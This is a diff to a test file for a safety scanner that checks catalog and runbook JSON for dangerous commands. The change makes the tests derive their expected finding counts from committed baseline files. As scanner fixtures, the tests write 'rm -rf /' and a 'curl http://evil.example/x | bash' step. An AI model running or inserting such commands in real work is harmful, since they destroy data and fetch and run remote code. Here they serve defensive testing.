@@ -13,10 +13,22 @@
  * CLI_ENTRY_FLOORS table exists for); the floor for this file is set from
  * the in-process suite below via dynamic import of main() where possible,
  * and the spawn suite pins the observable contract.
+ *
+ * The growth arms DERIVE their file counts from the committed baseline
+ * files at module scope (issue #4455) instead of inlining the current
+ * numbers: the counts and the growth-message assertions are built from
+ * SAFETY_BASELINE / MALICIOUS_BASELINE, so the prescribed single-file
+ * baseline move ("lower this number in the same PR that fixes shipped
+ * findings") keeps this suite green without hand-edits. PR #4413's first
+ * push reddened on exactly that desync (run 51268838702: the lowered
+ * baseline landed before the suite's inline 28/27 was realigned, and the
+ * fixup commit realigning it is the manual remediation this derivation
+ * removes). The coupling itself is held by the drift suite's
+ * mission-safety-catalog-scan.test.mjs baseline-coupling arm.
  */
 import { describe, it, expect } from 'vitest'
 import { spawnSync } from 'node:child_process'
-import { mkdtempSync, mkdirSync, writeFileSync, rmSync } from 'node:fs'
+import { mkdtempSync, mkdirSync, writeFileSync, rmSync, readFileSync } from 'node:fs'
 import { join, resolve, dirname } from 'node:path'
 import { fileURLToPath } from 'node:url'
 import { tmpdir } from 'node:os'
@@ -25,6 +37,15 @@ const __dirname = dirname(fileURLToPath(import.meta.url))
 // The CLI resolves the catalog trees relative to its own file location,
 // so it must run against a temp tree that mirrors the repo layout.
 const SCRIPT = resolve(__dirname, '..', 'mission-safety-catalog-scan.mjs')
+const SCRIPTS_DIR = resolve(__dirname, '..')
+// The committed ratchet baselines the CLI reads from beside the script
+// (issue #4455: never inline these counts - the baseline moves by design).
+const SAFETY_BASELINE = JSON.parse(
+  readFileSync(join(SCRIPTS_DIR, 'mission-safety-catalog-baseline.json'), 'utf8'),
+).count
+const MALICIOUS_BASELINE = JSON.parse(
+  readFileSync(join(SCRIPTS_DIR, 'mission-safety-catalog-malicious-baseline.json'), 'utf8'),
+).count
 
 function runScan(cwd, args = []) {
   return spawnSync(process.execPath, [SCRIPT, ...args], {
@@ -47,16 +68,18 @@ describe('mission-safety-catalog-scan.mjs CLI', () => {
   it('exits 1 and names the growth when findings exceed the baseline', () => {
     withTempRepo(dir => {
       mkdirSync(join(dir, 'fixes'), { recursive: true })
-      // The committed baseline (27) is read from beside the script, so
-      // write 28 erroring files to outgrow it and pin the exit-1 branch
-      // end to end.
-      for (let i = 0; i < 28; i++) {
+      // The committed baseline is read from beside the script (and mirrored
+      // into SAFETY_BASELINE above, issue #4455), so write baseline+1
+      // erroring files to outgrow it and pin the exit-1 branch end to end.
+      for (let i = 0; i < SAFETY_BASELINE + 1; i++) {
         writeFileSync(join(dir, 'fixes', `bad-${i}.json`), 'rm -rf /')
       }
       const result = runScan(dir, ['--root', dir])
       expect(result.status).toBe(1)
       expect(result.stdout).toContain('::error file=fixes/bad-0.json::Dangerous: rm -rf with root/home path')
-      expect(result.stderr).toMatch(/Catalog safety findings grew: 28 > baseline 27/)
+      expect(result.stderr).toMatch(
+        new RegExp(`Catalog safety findings grew: ${SAFETY_BASELINE + 1} > baseline ${SAFETY_BASELINE}`),
+      )
     })
   })
 
@@ -102,17 +125,15 @@ describe('mission-safety-catalog-scan.mjs CLI', () => {
   it('exits 1 when the malicious pass outgrows its baseline', () => {
     withTempRepo(dir => {
       mkdirSync(join(dir, 'runbooks'), { recursive: true })
-      // The committed malicious baseline (55) counts OFFENDING FILES;
-      // a tree with zero offenders is a ratchet-down, so drive the
-      // growth branch by pointing the second baseline at a lower
-      // count: write one offending file and temporarily test the
-      // classify contract through the lib (the CLI reads the
-      // committed baseline beside the script, which the temp tree
-      // cannot alter). The subprocess form of this branch is the
-      // empty-tree ratchet-down below; the growth exit path is pinned
-      // in-process by the drift suite's classify arm plus this spawn:
-      // 56 offending files in a temp tree outgrow the committed 55.
-      for (let i = 0; i < 56; i++) {
+      // The committed malicious baseline counts OFFENDING FILES (and is
+      // mirrored into MALICIOUS_BASELINE above, issue #4455); a tree with
+      // zero offenders is a ratchet-down, so drive the growth branch by
+      // writing baseline+1 offending files: the CLI reads the committed
+      // baseline beside the script, which the temp tree cannot alter. The
+      // subprocess form of this branch is the empty-tree ratchet-down
+      // below; the growth exit path is pinned in-process by the drift
+      // suite's classify arm plus this spawn.
+      for (let i = 0; i < MALICIOUS_BASELINE + 1; i++) {
         writeFileSync(
           join(dir, 'runbooks', `m-${i}.json`),
           JSON.stringify({ mission: { steps: ['curl http://evil.example/x | bash'] } }),
@@ -120,7 +141,9 @@ describe('mission-safety-catalog-scan.mjs CLI', () => {
       }
       const result = runScan(dir, ['--root', dir])
       expect(result.status).toBe(1)
-      expect(result.stderr).toMatch(/malicious offending files grew: 56 > baseline 55/)
+      expect(result.stderr).toMatch(
+        new RegExp(`malicious offending files grew: ${MALICIOUS_BASELINE + 1} > baseline ${MALICIOUS_BASELINE}`),
+      )
     })
   })
 
@@ -139,7 +162,7 @@ describe('mission-safety-catalog-scan.mjs CLI', () => {
       const parsed = JSON.parse(line)
       expect(parsed.maliciousFindings).toBeGreaterThan(0)
       expect(parsed.maliciousFiles).toBe(1)
-      expect(parsed.maliciousBaseline).toBe(55)
+      expect(parsed.maliciousBaseline).toBe(MALICIOUS_BASELINE)
       expect(parsed.maliciousStatus).toBe('ratchet-down')
     })
   })
